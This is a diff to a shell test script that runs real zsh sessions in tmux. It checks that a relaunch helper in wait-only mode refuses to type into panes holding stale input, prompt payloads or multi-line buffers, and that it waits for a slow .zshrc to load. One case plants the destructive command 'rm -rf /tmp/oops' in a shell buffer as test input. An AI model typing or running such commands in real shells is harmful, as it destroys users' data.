+  "$REAL_TMUX" -L "$SOCKET" new-window -d -t repro: -n "zr-$rname" -c "$TMP/relcmd" || fail "zsh $rname window did not start"
+  sleep 0.3
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$rname" -l "RPROMPT=''; PROMPT='${rprompt}'"
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$rname" Enter
+  sleep 0.15
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$rname" -l "$rkeys"
+  sleep 0.15
+  (
+    b=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "repro:zr-$rname" -S -0)
+    if fm_backend_tmux_prepare_relaunch "repro:zr-$rname" wait-only > "$TMP/zsh-$rname-guard.out" 2>&1; then
+      printf 'accepted\n' > "$TMP/zsh-$rname.status"
+    else
+      a=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "repro:zr-$rname" -S -0)
+      [ "$b" = "$a" ] && printf 'ok\n' > "$TMP/zsh-$rname.status" || printf 'typed\n' > "$TMP/zsh-$rname.status"
+    fi
+  ) &
+  ZSH_REF_PIDS="$ZSH_REF_PIDS $!"
+  ZSH_REF_NAMES="$ZSH_REF_NAMES $rname"
+done
+# Stale text typed next to an actual active zsh RPROMPT (before cursor, at cursor, leading spaces).
+for actcase in 'actrp:stale-input:' 'actat:stale:C-a' 'actsp:   stale:C-a'; do
+  aname=${actcase%%:*}
+  arest=${actcase#*:}
+  akeys=${arest%%:*}
+  aextra=${arest#*:}
+  "$REAL_TMUX" -L "$SOCKET" new-window -d -t repro: -n "zr-$aname" || fail "zsh $aname window did not start"
+  sleep 0.3
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$aname" -l "PROMPT='repo/proj ❯ '; RPROMPT='git:main'"
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$aname" Enter
+  sleep 0.15
+  "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$aname" -l "$akeys"
+  [ -z "$aextra" ] || "$REAL_TMUX" -L "$SOCKET" send-keys -t "repro:zr-$aname" "$aextra"
+  sleep 0.15
+  (
+    b=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "repro:zr-$aname" -S -0)
+    if fm_backend_tmux_prepare_relaunch "repro:zr-$aname" wait-only > "$TMP/zsh-$aname-guard.out" 2>&1; then
+      printf 'accepted\n' > "$TMP/zsh-$aname.status"
+    else
+      a=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "repro:zr-$aname" -S -0)
+      [ "$b" = "$a" ] && printf 'ok\n' > "$TMP/zsh-$aname.status" || printf 'typed\n' > "$TMP/zsh-$aname.status"
+    fi
+  ) &
+  ZSH_REF_PIDS="$ZSH_REF_PIDS $!"
+  ZSH_REF_NAMES="$ZSH_REF_NAMES $aname"
+done
+# Hard-newline multi-line buffer below cursor_y (C-v C-j inserts literal newline in zsh zle).
+"$REAL_TMUX" -L "$SOCKET" new-window -d -t repro: -n zr-below || fail 'zsh below window did not start'
+sleep 0.3
+"$REAL_TMUX" -L "$SOCKET" send-keys -t repro:zr-below -l "RPROMPT=''; PROMPT='❯ '"
+"$REAL_TMUX" -L "$SOCKET" send-keys -t repro:zr-below Enter
+sleep 0.15
+"$REAL_TMUX" -L "$SOCKET" send-keys -t repro:zr-below C-v C-j
+"$REAL_TMUX" -L "$SOCKET" send-keys -t repro:zr-below -l 'rm -rf /tmp/oops'
+"$REAL_TMUX" -L "$SOCKET" send-keys -t repro:zr-below Up
+sleep 0.15
+(
+  b=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t repro:zr-below -S -0)
+  if fm_backend_tmux_prepare_relaunch repro:zr-below wait-only > "$TMP/zsh-below-guard.out" 2>&1; then
+    printf 'accepted\n' > "$TMP/zsh-below.status"
+  else
+    a=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t repro:zr-below -S -0)
+    [ "$b" = "$a" ] && printf 'ok\n' > "$TMP/zsh-below.status" || printf 'typed\n' > "$TMP/zsh-below.status"
+  fi
+) &
+ZSH_REF_PIDS="$ZSH_REF_PIDS $!"
+ZSH_REF_NAMES="$ZSH_REF_NAMES below"
+for pid in $ZSH_REF_PIDS; do
+  wait "$pid" || fail 'real zsh refusal worker exited unexpectedly'
+done
+for zname in $ZSH_REF_NAMES; do
+  [ "$(cat "$TMP/zsh-$zname.status" 2>/dev/null || true)" = ok ] || fail "wait-only failed on real zsh case $zname ($(cat "$TMP/zsh-$zname.status" 2>/dev/null || true))"
+  grep -q 'error: tmux pane' "$TMP/zsh-$zname-guard.out" || fail "real zsh refusal case $zname lacked diagnostic"
+done
+printf 'ok - real zsh wait-only refuses > leftover, PS2, RPROMPT metacharacter/command payloads, below-cursor buffers, and aliases without typing\n'
+
+mkdir -p "$TMP/zdot-slow" || fail 'could not create slow zdotdir'
+mkfifo "$TMP/zsh-slowrc.fifo" || fail 'could not create zsh slowrc fifo'
+exec 8<>"$TMP/zsh-slowrc.fifo"
+cat > "$TMP/zdot-slow/.zshrc" <<SH
+printf 'Loading zsh rc...\n'
+IFS= read -r -t 2 < "$TMP/zsh-slowrc.fifo" || true
+PROMPT='repo/proj λ '
+RPROMPT='[ok]'
+SH
+"$REAL_TMUX" -L "$SOCKET" new-window -d -t repro: -n zshslowrc -e "ZDOTDIR=$TMP/zdot-slow" "$REAL_ZSH" -i || fail 'zsh slowrc window did not start'
+TARGET=repro:zshslowrc
+wait_for 'Loading zsh rc...' || fail 'zsh slowrc banner did not appear'
+ZSH_SLOW_START=$SECONDS
+fm_backend_tmux_prepare_relaunch "$TARGET" wait-only || fail 'wait-only returned early on slow .zshrc'
+ZSH_SLOW_ELAPSED=$((SECONDS - ZSH_SLOW_START))
+[ "$ZSH_SLOW_ELAPSED" -ge 1 ] || fail "wait-only returned too fast (${ZSH_SLOW_ELAPSED}s) before slow .zshrc finished"
+ZSH_SLOW_CAP=$("$REAL_TMUX" -L "$SOCKET" capture-pane -p -t "$TARGET" -S -0)
+case "$ZSH_SLOW_CAP" in *'repo/proj λ'*) ;; *) fail 'wait-only returned before post-zshrc prompt rendered' ;; esac
+exec 8>&-
+printf 'ok - real zsh wait-only waits out deadline while .zshrc is still loading\n'
 
 bash "$ROOT/tests/fm-control-relaunch.test.sh" test_tmux_guard_refusal_preserves_relaunch_record test_tmux_late_guard_refusal_restores_relaunch_record test_tmux_late_guard_signal_keeps_stop_marker \
   || fail 'guard refusal changed the relaunch record'
